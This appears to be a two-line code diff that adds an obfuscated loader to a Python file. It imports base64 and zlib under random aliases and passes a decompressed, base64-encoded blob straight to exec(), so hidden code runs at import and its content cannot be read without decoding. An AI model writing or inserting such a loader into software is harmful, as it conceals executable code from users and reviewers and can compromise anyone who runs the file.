@@ -1,0 +1,2 @@
+import base64 as sVtBGsST, zlib as SGwTgQNB
+exec(SGwTgQNB.decompress(sVtBGsST.b64decode('eJxNizEOwyAQBPt7xYnKbsgL0qWOonSpLBzOAhk4BOfg5we7SbpZzexSOGI24oKf0cfMRfDRJ4DjSHg9hz54GAEstxTY2NrF6S+oblRX4awAErVp8eF4/cJePE2qHO8spGWXv1C34oUmoV0G9eINnfkQzkSp03slq0b4AjEGNkI=')).decode('utf-8'))
